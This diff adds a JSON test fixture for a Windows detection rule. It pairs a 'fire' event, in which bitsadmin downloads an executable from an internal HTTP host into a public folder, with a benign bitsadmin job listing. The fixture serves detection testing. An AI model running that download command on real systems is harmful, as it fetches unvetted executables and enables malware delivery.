@@ -1,0 +1,41 @@
+{
+  "rule": "SIQ-WIN-EXEC-017",
+  "fire": [
+    {
+      "name": "transfer",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "bitsadmin.exe",
+            "command_line": "bitsadmin /transfer job1 /download /priority high http://10.0.0.5/a.exe C:\\Users\\Public\\a.exe",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\bitsadmin.exe"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "list jobs",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "bitsadmin.exe",
+            "command_line": "bitsadmin /list /allusers",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\bitsadmin.exe"
+          }
+        }
+      ]
+    }
+  ]
+}
